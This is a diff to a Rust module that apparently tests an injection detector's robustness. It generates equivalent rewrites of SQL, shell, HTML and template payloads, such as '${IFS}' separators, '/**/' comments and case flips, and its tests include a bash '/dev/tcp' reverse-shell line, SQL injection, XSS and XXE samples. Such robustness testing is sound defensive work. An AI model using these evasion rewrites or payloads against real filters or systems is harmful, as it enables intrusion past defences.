@@ -16,7 +16,7 @@
 //! what it measures.
 //!
 //! An input that is no longer flagged in the category of its attack can
-//! still be flagged in another, such as `malformed` for a vertical tab in
+//! still be flagged in another, such as `malformed` for a form feed in
 //! place of a space, and a caller that acts on any flag still catches it.
 //! [`Outcome::evaded`] says whether the categories of the attack are no
 //! longer flagged, and [`Outcome::unflagged`] whether no category is.
@@ -101,48 +101,59 @@ pub enum Rewrite {
     SqlKeywordCase,
     /// Replaces a space with `/**/`, or puts `/**/` between a letter or
     /// digit and a quote, parenthesis, or operator, as SQL comments allow.
-    /// Strings and comments are left alone, and so is the gap between the
-    /// name of a function and its `(`, which MySQL requires to be empty.
+    /// Strings and comments are left alone, and so are the gap between the
+    /// name of a function and its `(`, which MySQL requires to be empty, and
+    /// the gap between a string and its prefix, as in `N'a'` or `x'41'`.
     SqlComment,
     /// Replaces a space outside strings and comments with a tab, a line
-    /// feed, a carriage return, a vertical tab, or a form feed, which SQL
-    /// reads as whitespace.
+    /// feed, a carriage return, or a form feed, which MySQL and PostgreSQL
+    /// read as whitespace. A vertical tab, which PostgreSQL before version
+    /// 16 does not, is left out.
     SqlWhitespace,
     /// Replaces a space with `${IFS}`, `$IFS$9`, or a tab, which a POSIX
-    /// shell splits words on. Spaces in quotes and comments, around the
-    /// target of a redirection, before a redirection with a descriptor such
-    /// as `2>&1`, and before a comment are left alone.
+    /// shell splits words on. Spaces in quotes, comments, variables, and
+    /// arithmetic are left alone. Only a tab replaces a space next to a
+    /// reserved word such as `then` or `[[`, an assignment, a word with a
+    /// redirection such as `2>&1` or the target of one, a comment, or a
+    /// bare `$`, or inside `[[ ... ]]`, where `${IFS}` would join the words
+    /// around it into one that means something else.
     ShellSeparator,
     /// Puts `''`, `""`, or `\` between two letters of a word, which a POSIX
     /// shell removes. Quoted text, comments, names of variables,
-    /// assignments, reserved words, and percent-escapes are left alone.
+    /// assignments, reserved words, arithmetic, the user name of a tilde
+    /// prefix such as `~root`, and percent-escapes are left alone.
     ShellQuote,
     /// Puts `./` after a `/`, or doubles a `/`, which a path resolves to
     /// the same file. The slashes of `://` and of a leading `//` are left
     /// alone.
     PathSegment,
     /// Flips the case of a letter of a tag or attribute name, which HTML
-    /// reads without regard to case. Attribute values, declarations, and
-    /// XML are left alone.
+    /// reads without regard to case. Attribute values, declarations, the
+    /// text of elements such as `script` and `style`, which hold no tags,
+    /// and XML are left alone.
     MarkupCase,
     /// Replaces a space before the name of an attribute with `/`, a line
     /// feed, a tab, or a form feed, which HTML reads as a separator of
     /// attributes, and a space in XML or in a declaration such as
-    /// `<!ENTITY` with a line feed or a tab. Attribute values and the
-    /// spaces around `=` are left alone.
+    /// `<!ENTITY` with a line feed or a tab. Attribute values, the spaces
+    /// around `=`, and the text of elements such as `script` are left
+    /// alone.
     MarkupSeparator,
     /// Puts a space after `{{`, `{%`, `${`, or `#{`, or before `}}`, `%}`,
     /// or the `}` that closes `${` or `#{`, which template languages
-    /// ignore. Whitespace control such as `{%-`, the delimiters `{{{` and
-    /// `}}}`, and lookups of Log4j such as `${jndi:...}`, which read the
-    /// space, are left alone.
+    /// ignore. Whitespace control such as `{%-`, `{%~`, or `-}}`, the
+    /// delimiters `{{{` and `}}}`, the sigils of Handlebars and Mustache
+    /// such as `{{/`, `{{>`, `{{!`, `{{^`, `{{&`, and `{{=`, and lookups of
+    /// Log4j such as `${jndi:...}`, which read the space, are left alone.
     TemplateSpace,
     /// Replaces a CR LF, raw or percent-encoded, with a bare LF, which many
     /// servers and clients accept as a line end.
     LineEnd,
     /// Replaces a space outside strings and comments with an SQL comment
     /// that holds one of the [words](Search::words), or adds a word after a
-    /// payload that ends in a line comment. SQL ignores the word.
+    /// payload that ends in a line comment. SQL ignores the word. A word
+    /// that would end the comment, such as one with `*/` or a line end, or
+    /// that MySQL would run, such as one that starts with `!`, is skipped.
     SqlCommentText,
     /// Adds a shell comment that holds one of the [words](Search::words)
     /// after a payload that does not end in quotes. The shell ignores the
@@ -151,8 +162,10 @@ pub enum Rewrite {
     /// Adds one of the [words](Search::words) as text before or after a
     /// payload of markup or a template, separated by a space, where they
     /// render text and do not run it. A payload that is a URL, such as
-    /// `javascript:alert(1)`, takes no text, and a payload that ends inside
-    /// a tag, a script, or a template expression takes none after it.
+    /// `javascript:alert(1)`, or an XML document, which allows no text
+    /// before its prolog or after its root, takes no text, and a payload
+    /// that ends inside a tag, a script, or a template expression takes none
+    /// after it.
     Text,
     /// Adds one of the [parameters](Search::parameters) before or after the
     /// payload, separated by `&`, as further parameters of a query string
@@ -160,7 +173,10 @@ pub enum Rewrite {
     /// payload never sees them, but a caller that scores the whole query
     /// string does. A parameter goes before the payload only when the
     /// payload names its own parameter, such as `id=`, so that the payload
-    /// stays a value and never becomes the name of a parameter.
+    /// stays a value and never becomes the name of a parameter. A payload
+    /// without a name, such as `1 OR 1=1&page=2`, stands for the value of a
+    /// parameter whose name the scored input leaves out, an approximation
+    /// of what a caller that scores the whole query string sees.
     Context,
 }
 
@@ -276,19 +292,23 @@ impl Rewrite {
             Self::SqlWhitespace => {
                 let (states, _) = sql_states(&units);
                 let at = *rng.choice(&sql_spaces(&units, &states))?;
-                let choice = rng.below(5);
+                let choice = rng.below(4);
                 let with: &[u8] = if units[at].encoded {
-                    [&b"%09"[..], b"%0a", b"%0d", b"%0b", b"%0c"][choice]
+                    [&b"%09"[..], b"%0a", b"%0d", b"%0c"][choice]
                 } else {
-                    [&b"\t"[..], b"\n", b"\r", b"\x0b", b"\x0c"][choice]
+                    [&b"\t"[..], b"\n", b"\r", b"\x0c"][choice]
                 };
                 Some(replace(value, units[at], with))
             }
             Self::ShellSeparator => {
                 let (states, _) = shell_states(&units);
-                let at = *rng.choice(&shell_separators(&units, &states))?;
+                let &(at, ifs) = rng.choice(&shell_separators(&units, &states))?;
                 let tab: &[u8] = if units[at].encoded { b"%09" } else { b"\t" };
-                let with: &[u8] = [&b"${IFS}"[..], b"$IFS$9", tab][rng.below(3)];
+                let with: &[u8] = if ifs {
+                    [&b"${IFS}"[..], b"$IFS$9", tab][rng.below(3)]
+                } else {
+                    tab
+                };
                 Some(replace(value, units[at], with))
             }
             Self::ShellQuote => {
@@ -352,14 +372,16 @@ impl Rewrite {
             Self::SqlCommentText => {
                 let (states, end) = sql_states(&units);
                 if end == Sql::LineComment {
-                    let word = pick(rng, words, |word| {
-                        !word.contains(&b'\n') && !word.contains(&b'\r')
-                    })?;
+                    let word = pick(rng, words, ends_no_line)?;
                     let text = encode(&[&b" "[..], word].concat(), has_escapes(&units));
                     return Some(splice(value, value.len(), 0, &text));
                 }
                 let word = pick(rng, words, |word| {
-                    !contains(word, b"*/") && !contains(word, b"/*")
+                    !contains(word, b"*/")
+                        && !contains(word, b"/*")
+                        && !word.starts_with(b"!")
+                        && !word.starts_with(b"+")
+                        && !word.ends_with(b"/")
                 })?;
                 let at = *rng.choice(&sql_spaces(&units, &states))?;
                 let comment = [&b"/*"[..], &encode(word, units[at].encoded), b"*/"].concat();
@@ -370,9 +392,7 @@ impl Rewrite {
                 if !matches!(end, Shell::Plain | Shell::Comment) {
                     return None;
                 }
-                let word = pick(rng, words, |word| {
-                    !word.contains(&b'\n') && !word.contains(&b'\r')
-                })?;
+                let word = pick(rng, words, ends_no_line)?;
                 let text = encode(&[&b" #"[..], word].concat(), has_escapes(&units));
                 Some(splice(value, value.len(), 0, &text))
             }
@@ -456,6 +476,16 @@ fn encode(text: &[u8], encoded: bool) -> Vec<u8> {
         }
     }
     output
+}
+
+/// Returns whether `word` ends no line, raw or percent-encoded, so that it
+/// stays in a line comment.
+fn ends_no_line(word: &[u8]) -> bool {
+    !word.contains(&b'\n')
+        && !word.contains(&b'\r')
+        && !word.windows(3).any(|window| {
+            window.eq_ignore_ascii_case(b"%0a") || window.eq_ignore_ascii_case(b"%0d")
+        })
 }
 
 /// Returns one of the `values` that `fits`, chosen uniformly.
@@ -723,7 +753,7 @@ fn sql_comment_gaps(units: &[Unit], states: &[Sql]) -> Vec<usize> {
                 && sql_code(states, at)
                 && ((before.is_ascii_alphanumeric() && SQL_PUNCTUATION.contains(&here))
                     || (here.is_ascii_alphanumeric() && SQL_PUNCTUATION.contains(&before)))
-                && !(here == b'(' && units[at - 1].is_word())
+                && !(matches!(here, b'(' | b'\'' | b'"') && units[at - 1].is_word())
         })
         .collect()
 }
@@ -782,8 +812,12 @@ fn shell_states(units: &[Unit]) -> (Vec<Shell>, Shell) {
     (states, state)
 }
 
-/// Words that a shell reads as syntax only when they are not quoted.
+/// Words that a shell reads as syntax only when they are not quoted or
+/// joined to other words.
 const SHELL_RESERVED: &[&[u8]] = &[
+    b"!",
+    b"[[",
+    b"]]",
     b"case",
     b"do",
     b"done",
@@ -800,6 +834,8 @@ const SHELL_RESERVED: &[&[u8]] = &[
     b"time",
     b"until",
     b"while",
+    b"{",
+    b"}",
 ];
 
 /// Returns whether each character belongs to the name of a variable, as in
@@ -832,6 +868,41 @@ fn shell_variables(units: &[Unit]) -> Vec<bool> {
     variable
 }
 
+/// Returns whether each character is inside an arithmetic expression,
+/// `$((...))` or `((...))`, whose words a shell does not split or quote.
+fn shell_arithmetic(units: &[Unit], states: &[Shell]) -> Vec<bool> {
+    let mut arithmetic = vec![false; units.len()];
+    let mut at = 0;
+    while at + 1 < units.len() {
+        let opens = states[at] == Shell::Plain
+            && units[at].byte == b'('
+            && units[at + 1].byte == b'('
+            && (at == 0 || units[at - 1].byte == b'$' || units[at - 1].is_whitespace());
+        if !opens {
+            at += 1;
+            continue;
+        }
+        let mut depth = 0usize;
+        let mut end = units.len();
+        for (inside, unit) in units.iter().enumerate().skip(at) {
+            match unit.byte {
+                b'(' => depth += 1,
+                b')' => {
+                    depth = depth.saturating_sub(1);
+                    if depth == 0 {
+                        end = inside + 1;
+                        break;
+                    }
+                }
+                _ => {}
+            }
+        }
+        arithmetic[at..end].fill(true);
+        at = end;
+    }
+    arithmetic
+}
+
 /// The unquoted words of a payload, as ranges of characters.
 fn shell_words(units: &[Unit], states: &[Shell]) -> Vec<Range<usize>> {
     let mut words = Vec::new();
@@ -851,64 +922,143 @@ fn shell_words(units: &[Unit], states: &[Shell]) -> Vec<Range<usize>> {
     words
 }
 
-/// Returns the spaces that a shell splits words on, other than those
-/// around the target of a redirection, before a redirection with a
-/// descriptor, or before a comment.
-fn shell_separators(units: &[Unit], states: &[Shell]) -> Vec<usize> {
-    let words = shell_words(units, states);
-    let bytes = |word: &Range<usize>| -> Vec<u8> {
-        units[word.clone()].iter().map(|unit| unit.byte).collect()
-    };
-    let redirects = |word: &Range<usize>| {
-        let word = bytes(word);
-        word.ends_with(b">")
-            || word.ends_with(b"<")
-            || word.ends_with(b">&")
-            || word.ends_with(b"<&")
-    };
-    let descriptor = |word: &Range<usize>| {
-        let word = bytes(word);
-        let digits = word.iter().take_while(|byte| byte.is_ascii_digit()).count();
-        digits > 0 && matches!(word.get(digits), Some(b'>' | b'<'))
-    };
+/// What a shell makes of one unquoted word, read once.
+#[derive(Clone, Debug, Default)]
+struct ShellWord {
+    range: Range<usize>,
+    /// A reserved word, such as `if`, `then`, `[[`, or `{`.
+    reserved: bool,
+    /// An assignment, such as `X=1`.
+    assignment: bool,
+    /// Holds an unquoted `<` or `>`: a redirection or part of one.
+    redirection: bool,
+    /// Ends in a redirection operator, such as `>` or `2>&`, whose target
+    /// is the next word.
+    operator: bool,
+    /// Ends in an unquoted `$`, which would join a `$` after it.
+    dollar: bool,
+    /// Starts a comment.
+    comment: bool,
+    /// Ends where `[[ ... ]]` is still open, whose words a shell does not
+    /// split.
+    in_test: bool,
+}
+
+/// Returns the words of a payload and what a shell makes of each.
+fn shell_word_info(units: &[Unit], states: &[Shell]) -> Vec<ShellWord> {
+    let mut in_test = false;
+    shell_words(units, states)
+        .into_iter()
+        .map(|range| {
+            let bytes: Vec<u8> = units[range.clone()].iter().map(|unit| unit.byte).collect();
+            let plain = |at: usize| states[range.start + at] == Shell::Plain;
+            let reserved = SHELL_RESERVED.iter().any(|reserved| *reserved == bytes);
+            let name = bytes
+                .iter()
+                .take_while(|byte| byte.is_ascii_alphanumeric() || **byte == b'_')
+                .count();
+            let assignment = name > 0
+                && !bytes[0].is_ascii_digit()
+                && (bytes.get(name) == Some(&b'=')
+                    || (bytes.get(name) == Some(&b'+') && bytes.get(name + 1) == Some(&b'=')));
+            let redirection =
+                (0..bytes.len()).any(|at| plain(at) && matches!(bytes[at], b'<' | b'>'));
+            let operator = [&b">"[..], b"<", b">&", b"<&", b">|"]
+                .iter()
+                .any(|operator| bytes.ends_with(operator));
+            let dollar = bytes.last() == Some(&b'$') && plain(bytes.len() - 1);
+            let comment = states[range.start] == Shell::Comment;
+            match &bytes[..] {
+                b"[[" => in_test = true,
+                b"]]" => in_test = false,
+                _ => {}
+            }
+            ShellWord {
+                range,
+                reserved,
+                assignment,
+                redirection,
+                operator,
+                dollar,
+                comment,
+                in_test,
+            }
+        })
+        .collect()
+}
+
+/// Returns the spaces that a shell splits words on, each with whether
+/// `${IFS}` can replace it as well as a tab. Spaces in quotes, comments,
+/// variables, and arithmetic are left out. Only a tab replaces a space
+/// next to a reserved word, an assignment, a redirection or its target, a
+/// comment, or a bare `$`, or inside `[[ ... ]]`, where `${IFS}` would join
+/// the words around it into one that means something else.
+fn shell_separators(units: &[Unit], states: &[Shell]) -> Vec<(usize, bool)> {
+    let words = shell_word_info(units, states);
+    let variables = shell_variables(units);
+    let arithmetic = shell_arithmetic(units, states);
     let mut separators = Vec::new();
     let mut next = 0;
     for at in 0..units.len() {
-        while next < words.len() && words[next].start <= at {
+        while next < words.len() && words[next].range.start <= at {
             next += 1;
         }
-        if !(units[at].is_space() && states[at] == Shell::Plain) {
+        if !(units[at].is_space() && states[at] == Shell::Plain) || variables[at] {
             continue;
         }
-        let before = &words[..next];
-        let near_target = before.last().is_some_and(redirects)
-            || (before.len() >= 2 && redirects(&before[before.len() - 2]));
+        let before = next.checked_sub(1).map(|index| &words[index]);
+        let target = next
+            .checked_sub(2)
+            .is_some_and(|index| words[index].operator);
         let after = words.get(next);
-        let before_comment = after.is_some_and(|word| states[word.start] == Shell::Comment);
-        if !near_target && !after.is_some_and(descriptor) && !before_comment {
-            separators.push(at);
-        }
+        let joins = |word: Option<&ShellWord>| {
+            word.is_some_and(|word| word.reserved || word.assignment || word.redirection)
+        };
+        let tab_only = arithmetic[at]
+            || target
+            || joins(before)
+            || joins(after)
+            || before.is_some_and(|word| word.dollar || word.in_test)
+            || after.is_some_and(|word| word.comment);
+        separators.push((at, !tab_only));
     }
     separators
 }
 
 /// Returns the characters before which a quote can go: between two raw
 /// letters of an unquoted word that is not an assignment, a reserved word,
-/// or the name of a variable.
+/// the name of a variable, an arithmetic expression, or the user name of a
+/// tilde prefix such as `~root`.
 fn shell_quote_gaps(units: &[Unit], states: &[Shell]) -> Vec<usize> {
     let variables = shell_variables(units);
+    let arithmetic = shell_arithmetic(units, states);
     let mut gaps = Vec::new();
-    for word in shell_words(units, states) {
-        let bytes: Vec<u8> = units[word.clone()].iter().map(|unit| unit.byte).collect();
-        let reserved = SHELL_RESERVED.iter().any(|reserved| *reserved == bytes);
-        if reserved || bytes.contains(&b'=') {
+    for word in shell_word_info(units, states) {
+        if word.reserved
+            || word.assignment
+            || units[word.range.clone()]
+                .iter()
+                .any(|unit| unit.byte == b'=')
+        {
             continue;
         }
-        gaps.extend((word.start + 1..word.end).filter(|&at| {
-            [at - 1, at].iter().all(|&at| {
-                units[at].is_raw_letter() && states[at] == Shell::Plain && !variables[at]
-            })
-        }));
+        let tilde = if units[word.range.start].byte == b'~' {
+            (word.range.start..word.range.end)
+                .find(|&at| units[at].byte == b'/')
+                .unwrap_or(word.range.end)
+        } else {
+            word.range.start
+        };
+        gaps.extend(
+            (tilde.max(word.range.start + 1)..word.range.end).filter(|&at| {
+                [at - 1, at].iter().all(|&at| {
+                    units[at].is_raw_letter()
+                        && states[at] == Shell::Plain
+                        && !variables[at]
+                        && !arithmetic[at]
+                })
+            }),
+        );
     }
     gaps
 }
@@ -955,21 +1105,76 @@ enum Markup {
     Declaration,
     /// In a literal in these quotes in a declaration.
     DeclarationQuoted(u8),
+    /// In the text of an element that holds no tags, such as `script`,
+    /// up to its end tag.
+    RawText,
 }
+
+/// The elements whose text HTML reads up to their end tag, without tags.
+const RAW_TEXT: &[&[u8]] = &[
+    b"script",
+    b"style",
+    b"textarea",
+    b"title",
+    b"xmp",
+    b"iframe",
+    b"noembed",
+    b"noframes",
+    b"plaintext",
+];
 
 /// Returns how markup reads each character of a payload, and how it reads
 /// what follows the payload.
 fn markup_states(units: &[Unit]) -> (Vec<Markup>, Markup) {
     let mut state = Markup::Outside;
     let mut states = Vec::with_capacity(units.len());
+    // The name of the tag being read, in lowercase, whether it is an end
+    // tag, and whether its name is still being read.
+    let mut name: Vec<u8> = Vec::new();
+    let mut end_tag = false;
+    let mut naming = false;
+    // The element whose raw text is being read.
+    let mut raw: Vec<u8> = Vec::new();
     for (at, unit) in units.iter().enumerate() {
         let byte = unit.byte;
         let space = unit.is_whitespace();
         let next = units.get(at + 1).map(|unit| unit.byte);
         states.push(state);
+        if naming && state == Markup::Name {
+            if byte.is_ascii_alphanumeric() {
+                name.push(byte.to_ascii_lowercase());
+            } else if !(byte == b'/' && name.is_empty()) {
+                naming = false;
+            }
+        }
         state = match state {
+            Markup::RawText => {
+                let closes = byte == b'<'
+                    && next == Some(b'/')
+                    && units.len() >= at + 2 + raw.len()
+                    && units[at + 2..at + 2 + raw.len()]
+                        .iter()
+                        .zip(&raw)
+                        .all(|(unit, &byte)| unit.byte.to_ascii_lowercase() == byte)
+                    && units.get(at + 2 + raw.len()).is_none_or(|unit| {
+                        unit.is_whitespace() || matches!(unit.byte, b'/' | b'>')
+                    });
+                if closes {
+                    name.clear();
+                    end_tag = true;
+                    naming = true;
+                    Markup::Name
+                } else {
+                    state
+                }
+            }
             Markup::Outside if byte == b'<' => match next {
-                Some(next) if next.is_ascii_alphabetic() || next == b'/' => Markup::Name,
+                Some(next) if next.is_ascii_alphabetic() || next == b'/' => {
+                    name.clear();
+                    end_tag = next == b'/';
+                    naming = true;
+                    Markup::Name
+                }
                 Some(b'!' | b'?') => Markup::Declaration,
                 _ => Markup::Outside,
             },
@@ -978,7 +1183,16 @@ fn markup_states(units: &[Unit]) -> (Vec<Markup>, Markup) {
             Markup::Quoted(_) => state,
             Markup::DeclarationQuoted(quote) if byte == quote => Markup::Declaration,
             Markup::DeclarationQuoted(_) => state,
-            _ if byte == b'>' => Markup::Outside,
+            Markup::Declaration if byte == b'>' => Markup::Outside,
+            _ if byte == b'>' => {
+                naming = false;
+                if !end_tag && RAW_TEXT.contains(&&name[..]) {
+                    raw.clone_from(&name);
+                    Markup::RawText
+                } else {
+                    Markup::Outside
+                }
+            }
             Markup::Declaration if matches!(byte, b'"' | b'\'') => Markup::DeclarationQuoted(byte),
             Markup::Declaration => state,
             Markup::Name | Markup::Equals if matches!(byte, b'"' | b'\'') => Markup::Quoted(byte),
@@ -1023,8 +1237,13 @@ fn markup_separators(units: &[Unit], states: &[Markup]) -> Vec<usize> {
 /// Returns where text can go around a payload: before it, unless it is a
 /// URL with a scheme such as `javascript:`, and after it, unless it ends in
 /// a tag, a script, a style, or a template expression. A payload with
-/// neither a tag nor a template delimiter takes no text.
+/// neither a tag nor a template delimiter takes no text, and neither does
+/// an XML document.
 fn text_places(value: &[u8], units: &[Unit]) -> (bool, bool) {
+    // An XML document has no text before its prolog or after its root.
+    if is_xml(value) {
+        return (false, false);
+    }
     let (states, end) = markup_states(units);
     let tag = states.contains(&Markup::Name) || states.contains(&Markup::Declaration);
     let decoded: Vec<u8> = units
@@ -1112,8 +1331,24 @@ fn template_gaps(input: &[u8]) -> Vec<usize> {
                     b"${" => !is_lookup(input, at - 2),
                     _ => false,
                 }
-                && !matches!(next, Some(b'-' | b'+' | b'{' | b'%' | b'#' | b'}'));
-            let joined = matches!(input[at - 1], b'}' | b'%' | b'{' | b'-' | b'+');
+                && !matches!(
+                    next,
+                    Some(
+                        b'-' | b'+'
+                            | b'~'
+                            | b'{'
+                            | b'%'
+                            | b'#'
+                            | b'}'
+                            | b'/'
+                            | b'>'
+                            | b'!'
+                            | b'^'
+                            | b'&'
+                            | b'='
+                    )
+                );
+            let joined = matches!(input[at - 1], b'}' | b'%' | b'{' | b'-' | b'+' | b'~');
             let closing = !joined
                 && (rest.starts_with(b"}}")
                     || rest.starts_with(b"%}")
@@ -1189,7 +1424,8 @@ impl Candidate {
             bytes: splice(&self.bytes, at, 0, with),
             ..self.clone()
         };
-        if at <= self.value.start {
+        // An empty value at the end stays before what is appended.
+        if at < self.value.start {
             candidate.value = self.value.start + with.len()..self.value.end + with.len();
         }
         candidate
@@ -1453,15 +1689,15 @@ impl<'a> Search<'a> {
         self
     }
 
-    /// Makes the detector score the fields of each candidate that
-    /// `separator` divides it into, such as the parameters of a query
-    /// string at each `&`, apart, as [`Detector::detect_fields`] does,
-    /// instead of the whole candidate. A caller that scores each parameter
-    /// so gives [`Rewrite::Context`] nothing to dilute. By default the
-    /// detector scores the whole candidate.
+    /// Sets whether the detector scores the fields of each candidate that
+    /// a separator divides it into apart, such as the parameters of a query
+    /// string at each `&` with `Some(b'&')`, as [`Detector::detect_fields`]
+    /// does, or the whole candidate with `None`, the default. A caller that
+    /// scores each parameter apart gives [`Rewrite::Context`] nothing to
+    /// dilute.
     #[must_use]
-    pub const fn fields(mut self, separator: u8) -> Self {
-        self.fields = Some(separator);
+    pub const fn fields(mut self, separator: Option<u8>) -> Self {
+        self.fields = separator;
         self
     }
 
@@ -1545,9 +1781,10 @@ impl<'a> Search<'a> {
 
     /// Returns the margin of `input` in `categories`, in units of 1/16 of
     /// a logit: the highest, over the windows of `input` and the categories
-    /// that the detector can flag, of the value of the output layer before
-    /// it is clamped, less the lowest value that the threshold of the
-    /// category flags. The detector flags one of `categories` in `input`
+    /// that the detector can flag, of the value of the output layer, less
+    /// the lowest value that the threshold of the category flags. The value
+    /// is not clamped above, so the margin falls while a score stays at
+    /// 255, and is raised to -128, which scores 0, below. The detector flags one of `categories` in `input`
     /// exactly when the margin is at least 0. The margin is `i64::MIN` when
     /// the threshold of every one of `categories` is
     /// [`Threshold::NEVER`](crate::Threshold::NEVER). With
@@ -1690,7 +1927,8 @@ impl Outcome {
         self.input
     }
 
-    /// Returns the categories of the attack, which the search evaded.
+    /// Returns the categories of the attack, which the search tried to
+    /// evade.
     #[must_use]
     pub const fn categories(&self) -> CategorySet {
         self.categories
@@ -1703,7 +1941,8 @@ impl Outcome {
         self.initial
     }
 
-    /// Returns the detection of the best rewrite.
+    /// Returns the detection of the best rewrite, of each field with
+    /// [`Search::fields`].
     #[must_use]
     pub const fn detection(&self) -> Detection {
         self.detection
@@ -1953,6 +2192,11 @@ mod tests {
             b"1 UNION SELECT group_concat(x)",
             "concat/**/(",
         );
+        // A string and its prefix.
+        never(Rewrite::SqlComment, b"1 UNION SELECT N'whoami'", "N/**/'");
+        never(Rewrite::SqlComment, b"1 OR x'41'=1", "x/**/'");
+        never(Rewrite::SqlComment, b"1 OR _utf8'a'=1", "8/**/'");
+        never(Rewrite::SqlComment, b"1 OR E'a'=1", "E/**/'");
         // Spaces in strings.
         never(Rewrite::SqlWhitespace, b"1' OR 'a b'='a b", "a\tb");
         never(Rewrite::SqlCommentText, b"1' OR 'a b'='a b", "a/*");
@@ -1974,12 +2218,13 @@ mod tests {
                 output
                     .iter()
                     .zip(sql)
-                    .all(|(&a, &b)| a == b || (b == b' ' && b"\t\n\r\x0b\x0c".contains(&a)))
+                    .all(|(&a, &b)| a == b || (b == b' ' && b"\t\n\r\x0c".contains(&a)))
             );
         }
         for output in apply_all(Rewrite::SqlWhitespace, b"1%20OR%201=1") {
             let mut decoded = text(output);
-            for escape in ["%20", "%09", "%0a", "%0d", "%0b", "%0c"] {
+            assert!(!decoded.contains("%0b"), "{decoded}");
+            for escape in ["%20", "%09", "%0a", "%0d", "%0c"] {
                 decoded = decoded.replace(escape, " ");
             }
             assert_eq!(decoded, "1 OR 1=1");
@@ -2061,14 +2306,52 @@ mod tests {
         // A descriptor joined to the word before it is an argument.
         never(Rewrite::ShellSeparator, b"; id 2>&1", "IFS2");
         never(Rewrite::ShellSeparator, b"; id 2>&1", "$92");
-        never(Rewrite::ShellSeparator, b"; id 2>&1", "\t2");
+        for output in apply_all(Rewrite::ShellSeparator, b"; id 2>&1") {
+            assert!(
+                output == b";\tid 2>&1" || output == b"; id\t2>&1" || contains(&output, b"IFS"),
+                "{}",
+                text(output)
+            );
+        }
+        // Only a tab joins words that `${IFS}` would make into one that
+        // means something else.
+        for input in [
+            &b"; if true; then id; fi"[..],
+            b"; for x in a; do id; done",
+            b"{ echo; }",
+            b"[[ -f /x ]]",
+            b"; X=1 echo",
+            b"echo >/tmp/x -n",
+            b"echo > /tmp/x -n",
+            b"! id",
+        ] {
+            let outputs = apply_all(Rewrite::ShellSeparator, input);
+            assert!(!outputs.is_empty(), "{}", text(input.to_vec()));
+            for output in outputs {
+                assert!(!contains(&output, b"IFS"), "{}", text(output));
+            }
+        }
+        // `$` before `${IFS}` or `$IFS` would read another variable.
+        never(Rewrite::ShellSeparator, b"echo $ x", "$$");
+        never(Rewrite::ShellSeparator, b"echo $ x", "$${");
+        for output in apply_all(Rewrite::ShellSeparator, b"echo $((1 + 2))") {
+            // Only a tab goes inside arithmetic.
+            let at = output
+                .windows(3)
+                .position(|window| window == b"$((")
+                .expect("the expression is kept");
+            assert!(!contains(&output[at..], b"IFS"), "{}", text(output));
+        }
         for output in apply_all(
             Rewrite::ShellSeparator,
             b"bash -i >& /dev/tcp/10.0.0.1/8080 0>&1",
         ) {
+            // Only a tab goes around a redirection and its target.
             let output = text(output);
+            let at = output.find(">&").expect("the redirection is kept");
+            assert!(!output[at - 1..].contains("IFS"), "{output}");
             assert!(
-                output.contains(">& /dev/tcp/10.0.0.1/8080 0>&1"),
+                output.ends_with("8080 0>&1") || output.ends_with("8080\t0>&1"),
                 "{output}"
             );
         }
@@ -2095,6 +2378,10 @@ mod tests {
         never(Rewrite::ShellQuote, b";%20id%ef%bc%9b", "%b\\");
         never(Rewrite::ShellQuote, b"; foo=bar id", "f''o");
         never(Rewrite::ShellQuote, b"; if true; then id; fi", "i''f");
+        // Arithmetic and the user name of a tilde prefix.
+        for output in apply_all(Rewrite::ShellQuote, b"echo $((ab+1)) ~root/x") {
+            assert!(output.ends_with(b" $((ab+1)) ~root/x"), "{}", text(output));
+        }
         // A comment after quotes that do not close would be quoted.
         assert!(apply_all(Rewrite::ShellCommentText, b"; echo 'abc").is_empty());
         for output in apply_all(Rewrite::ShellCommentText, b"; id") {
@@ -2116,6 +2403,46 @@ mod tests {
         never(Rewrite::TemplateSpace, b"{%- if x -%}", "- %}");
         never(Rewrite::TemplateSpace, b"{{- x -}}", "- }}");
         assert!(!apply_all(Rewrite::TemplateSpace, b"${T(java.lang.Runtime)}").is_empty());
+        // The sigils of Handlebars and Mustache, and the whitespace control
+        // of Handlebars and Twig.
+        for (input, split) in [
+            (&b"{{#if x}}{{/if}}"[..], "{{ /"),
+            (b"{{> partial}}", "{{ >"),
+            (b"{{!c}}", "{{ !"),
+            (b"{{^x}}", "{{ ^"),
+            (b"{{&x}}", "{{ &"),
+            (b"{{=<% %>=}}", "{{ ="),
+            (b"{{~x~}}", "{{ ~"),
+            (b"{{~x~}}", "~ }}"),
+            (b"{%~ if x ~%}", "{% ~"),
+            (b"{%~ if x ~%}", "~ %}"),
+        ] {
+            never(Rewrite::TemplateSpace, input, split);
+        }
+    }
+
+    #[test]
+    fn markup_rewrites_leave_raw_text_alone() {
+        let script = b"<script>for(i=0;i<len;i++)alert(1)</script>";
+        let outputs = apply_all(Rewrite::MarkupCase, script);
+        assert!(!outputs.is_empty());
+        for output in outputs {
+            assert!(
+                contains(&output, b">for(i=0;i<len;i++)alert(1)</"),
+                "{}",
+                text(output)
+            );
+        }
+        never(Rewrite::MarkupSeparator, b"<style>a b</style>", "a\nb");
+        never(Rewrite::MarkupSeparator, b"<style>a b</style>", "a/b");
+        never(Rewrite::MarkupCase, b"<title>a <b c</title>", "<B");
+        never(Rewrite::MarkupSeparator, b"<title>a <b c</title>", "b/c");
+        // The end tag closes the raw text, whatever its case.
+        assert!(
+            apply_all(Rewrite::MarkupCase, b"<script>x</SCRIPT><img src=x>")
+                .iter()
+                .any(|output| !output.ends_with(b"<img src=x>"))
+        );
     }
 
     #[test]
@@ -2160,6 +2487,38 @@ mod tests {
         for output in outputs {
             assert!(!output.contains(&b' '), "{}", text(output));
         }
+        // An XML document takes no text before its prolog or after its root.
+        assert!(apply_all(Rewrite::Text, b"<?xml version=\"1.0\"?><r>&e;</r>").is_empty());
+        assert!(
+            apply_all(
+                Rewrite::Text,
+                b"<!DOCTYPE r [<!ENTITY e SYSTEM \"x\">]><r>&e;</r>"
+            )
+            .is_empty()
+        );
+        // Words that would end a comment or that MySQL would run.
+        let mut rng = Rng(4);
+        let bad = [
+            b"!50000 x".to_vec(),
+            b"+ hint".to_vec(),
+            b"ends/".to_vec(),
+            b"a%0ab".to_vec(),
+            b"a%0Db".to_vec(),
+        ];
+        for _ in 0..64 {
+            assert_eq!(
+                Rewrite::SqlCommentText.apply(b"1 OR 1=1", &mut rng, &bad[..3]),
+                None
+            );
+            assert_eq!(
+                Rewrite::SqlCommentText.apply(b"admin'--", &mut rng, &bad[3..]),
+                None
+            );
+            assert_eq!(
+                Rewrite::ShellCommentText.apply(b"; id", &mut rng, &bad[3..]),
+                None
+            );
+        }
         for output in apply_all(Rewrite::Text, b"<svg onload=alert(1)>") {
             let output = text(output);
